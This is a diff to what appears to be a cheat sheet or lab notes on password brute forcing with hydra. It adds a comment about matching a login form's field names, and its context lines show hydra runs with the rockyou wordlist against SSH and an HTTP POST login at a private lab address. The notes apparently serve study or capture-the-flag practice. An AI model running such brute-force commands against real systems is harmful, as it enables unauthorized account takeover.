@@ -66,6 +66,7 @@ hydra -l frank -P /usr/share/wordlists/rockyou.txt -s 2222 10.113.174.107 ssh
 ```bash
 # HTTP POST form brute force
 # Syntax: http-post-form "/path:param1=^USER^&param2=^PASS^:F=failure_string"
+# inspect > check 'name' attributes and amend 'username' and 'password if necessary 
 hydra -l admin -P /usr/share/wordlists/rockyou.txt 10.113.174.107 http-post-form "/login:username=^USER^&password=^PASS^:F=Invalid credentials"
 
 # HTTP GET form
